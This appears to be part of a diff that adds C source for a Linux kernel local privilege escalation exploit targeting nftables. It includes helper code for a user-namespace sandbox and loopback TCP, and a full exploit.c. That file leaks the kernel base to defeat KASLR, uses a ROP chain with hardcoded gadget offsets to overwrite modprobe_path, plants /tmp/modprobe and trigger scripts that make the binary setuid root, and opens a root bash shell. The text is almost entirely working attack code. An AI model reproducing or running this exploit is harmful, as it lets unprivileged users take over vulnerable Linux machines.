+  }
+  if ((groups_fd = open("/proc/self/setgroups", O_RDWR)) < 0) {
+    goto end;
+  }
+  if (write(groups_fd, "deny", 4) < 0) {
+    goto end;
+  }
+  if ((gid_fd = open("/proc/self/gid_map", O_RDWR)) < 0) {
+    goto end;
+  }
+  if (write(gid_fd, "0 1000 1", 8) < 0) {
+    goto end;
+  }
+  ret = 0;
+  end:
+    if (gid_fd > 0) {
+      close(gid_fd);
+    }
+  if (groups_fd > 0) {
+    close(groups_fd);
+  }
+  if (uid_fd > 0) {
+    close(uid_fd);
+  }
+  return ret;
+}
+
+void tcp_send(char * buf, size_t len) {
+  int s;
+  struct sockaddr_in sin = {};
+
+  sin.sin_family = AF_INET;
+  sin.sin_addr.s_addr = inet_addr("127.0.0.1");
+  sin.sin_port = htons(SERVER_PORT);
+
+  s = socket(AF_INET, SOCK_STREAM, 0);
+  if (s < 0) {
+    perror("socket");
+    exit(EXIT_FAILURE);
+  }
+  if (connect(s, (struct sockaddr * ) & sin, sizeof(sin)) < 0) {
+    perror("connect");
+    exit(EXIT_FAILURE);
+  }
+  if (send(s, buf, len, 0) < 0) {
+    perror("send");
+    exit(EXIT_FAILURE);
+  }
+  close(s);
+}
+
+void tcp_server(void * handler) {
+  int opt = 1, c, s;
+  struct sockaddr_in sin = {};
+  socklen_t sin_sz = sizeof(sin);
+
+  sin.sin_family = AF_INET;
+  sin.sin_addr.s_addr = inet_addr("127.0.0.1");
+  sin.sin_port = htons(SERVER_PORT);
+
+  s = socket(AF_INET, SOCK_STREAM, 0);
+  if (s < 0) {
+    perror("socket");
+    exit(EXIT_FAILURE);
+  }
+  if (setsockopt(s, SOL_SOCKET, SO_REUSEADDR | SO_REUSEPORT, & opt, sizeof(opt))) {
+    perror("setsockopt");
+    exit(EXIT_FAILURE);
+  }
+  if (bind(s, (struct sockaddr * ) & sin, sizeof(sin)) < 0) {
+    perror("bind");
+    exit(EXIT_FAILURE);
+  }
+  if (listen(s, 0) < 0) {
+    perror("listen");
+    exit(EXIT_FAILURE);
+  }
+  while (true) {
+    c = accept(s, (struct sockaddr * ) & sin, (socklen_t * ) & sin_sz);
+    if (c > 0) {
+      ((void( * )(int)) handler)(c);
+    }
+  }
+  close(s);
+}
+
+#endif // __UTILS_H__
+```
+
+``` cpp
+// exploit.c
+#define _GNU_SOURCE
+#include <stdio.h>
+#include <string.h>
+#include <pthread.h>
+#include <sys/stat.h>
+#include <arpa/inet.h>
+#include "nftpwn.h"
+#include "utils.h"
+
+#define TCP_WRITE_XMIT_OFF 0x7CA896
+
+uint64_t kernel_base;
+
+void tcp_handler(int s) {
+  int len;
+  char buf[0x100];
+
+  while (true) {
+    len = recv(s, buf, sizeof(buf), 0);
+    if (len == sizeof(buf) && kernel_base == 0) {
+      memcpy( & kernel_base, buf, sizeof(kernel_base));
+      kernel_base -= TCP_WRITE_XMIT_OFF;
+      break;
+    }
+  }
+}
+
+void rop(uint64_t * rop_buf) {
+  int rop_len = 0;
+
+  rop_buf[rop_len++] = kernel_base + 0x083820; // pop rdi; ret; 
+  rop_buf[rop_len++] = kernel_base + 0x1654D81; // &modprobe_path
+  rop_buf[rop_len++] = kernel_base + 0x08378f; // pop rbp; ret; 
+  rop_buf[rop_len++] = 0x2f706d74;
+  rop_buf[rop_len++] = kernel_base + 0x56dcb3; // mov dword ptr [rdi], ebp; clc; jmp qword ptr [rsi + 0xf]; 
+}
+
+void eop() {
+  FILE * modprobe_fp, * script_fp, * trigger_fp;
+  char modprobe_path[0x100], exe_path[0x400] = {};
+  char * argv[3] = {};
+
+  // loop until modprobe_path overwritten
+  while (true) {
+    modprobe_fp = fopen("/proc/sys/kernel/modprobe", "r");
+    if (modprobe_fp == NULL) {
+      exit(EXIT_FAILURE);
+    }
+    if (fgets(modprobe_path, sizeof(modprobe_path), modprobe_fp) == NULL) {
+      exit(EXIT_FAILURE);
+    }
+    fclose(modprobe_fp);
+
+    if (strcmp(modprobe_path, "/sbin/modprobe\n")) {
+      break;
+    }
+    sleep(1);
+  }
+
+  // create script to be executed by root
+  if (readlink("/proc/self/exe", exe_path, sizeof(exe_path)) < 0) {
+    exit(EXIT_FAILURE);
+  }
+  script_fp = fopen("/tmp/modprobe", "w+");
+  if (script_fp == NULL) {
+    exit(EXIT_FAILURE);
+  }
+  fprintf(script_fp, "#!/bin/sh\n");
+  fprintf(script_fp, "chown root:root \"%s\"\n", exe_path);
+  fprintf(script_fp, "chmod u+s \"%s\"\n", exe_path);
+  fclose(script_fp);
+  chmod("/tmp/modprobe", 0755);
+
+  // create trigger script
+  trigger_fp = fopen("/tmp/DxNtuO", "w+");
+  if (trigger_fp == NULL) {
+    exit(EXIT_FAILURE);
+  }
+  fwrite("\xff\xff\xff\xff", sizeof(char), 4, trigger_fp);
+  fclose(trigger_fp);
+  chmod("/tmp/DxNtuO", 0755);
+
+  // elevate privileges
+  argv[0] = "/tmp/DxNtuO";
+  execv(argv[0], argv);
+
+  printf("[*] Cleaning up...\n");
+  unlink("/tmp/modprobe");
+  unlink("/tmp/DxNtuO");
+
+  printf("[*] Getting root shell...\n");
+  argv[0] = exe_path;
+  argv[1] = "DxNtuO";
+  execv(argv[0], argv);
+
+  exit(EXIT_SUCCESS);
+}
+
+void shell() {
+  setresuid(0, 0, 0);
+  system("bash");
+  exit(EXIT_SUCCESS);
+}
+
+int main(int argc, char * argv[]) {
+  int s;
+  char buf[0x100];
+  pthread_t thread_id;
+  struct nftnl_rule * rule;
+  struct nftnl_expr * expr;
+  uint32_t pktlen = 0x134;
+  nftpwn_base_chain_param base_param = {
+    .hooknum = NF_INET_LOCAL_OUT,
+    .prio = 0
+  };
+
+  if (argc > 1) {
+    shell();
+  }
+  if (fork()) {
+    eop();
+  }
+
+  printf("[*] Initializing...\n");
+  if (setup_sandbox() < 0) {
+    exit(EXIT_FAILURE);
+  }
+
+  memset(buf, 0x41, sizeof(buf));
+  system("ip link set dev lo up");
+  pthread_create( & thread_id, NULL, tcp_server, tcp_handler);
+  sleep(1);
+
+  // Get kernel base
+  printf("[*] Bypassing KASLR...\n");
+  nftpwn_add_table(NFPROTO_IPV4, "table1", NULL, 0);
+  nftpwn_add_chain(NFPROTO_IPV4, "table1", "chain1", & base_param);
+
+  rule = nftnl_rule_alloc();
+  nftpwn_rule_add_payload_set(rule, NFT_PAYLOAD_NETWORK_HEADER, 52, 0xf0, 0x3fffffd6);
+  nftpwn_add_rule(NFPROTO_IPV4, "table1", "chain1", rule);
+
+  tcp_send(buf, sizeof(buf));
+  sleep(3);
+
+  if (kernel_base == 0 || (kernel_base & 0xfffff)) {
+    printf("[-] Failed to get kernel base\n");
+    exit(EXIT_FAILURE);
+  }
+  nftpwn_del_chain(NFPROTO_IPV4, "table1", "chain1");
+  printf("    Kernel base: %p\n", kernel_base);
+
+  // Code execution
+  printf("[*] Overwriting modprobe...\n");
+  nftpwn_add_table(NFPROTO_IPV4, "table1", NULL, 0);
+  nftpwn_add_chain(NFPROTO_IPV4, "table1", "chain1", & base_param);
+  nftpwn_add_chain(NFPROTO_IPV4, "table1", "chain2", NULL);
+
+  rule = nftnl_rule_alloc();
+  nftpwn_rule_add_meta_get(rule, NFT_META_LEN, NFT_REG32_00);
+  nftpwn_rule_add_cmp(rule, NFT_CMP_EQ, NFT_REG32_00, & pktlen, sizeof(pktlen));
+  nftpwn_rule_add_immediate_verdict(rule, NFT_JUMP, "chain2");
+  nftpwn_add_rule(NFPROTO_IPV4, "table1", "chain1", rule);
+
+  rule = nftnl_rule_alloc();
+  nftpwn_rule_add_payload(rule, NFT_PAYLOAD_NETWORK_HEADER, 52, 0xf0, 0x3fffffd6);
+  nftpwn_add_rule(NFPROTO_IPV4, "table1", "chain2", rule);
+
+  rop((uint64_t * ) buf);
+  tcp_send(buf, sizeof(buf));
+
+  // Should never reach here
+
+  return 0;
+}
+```
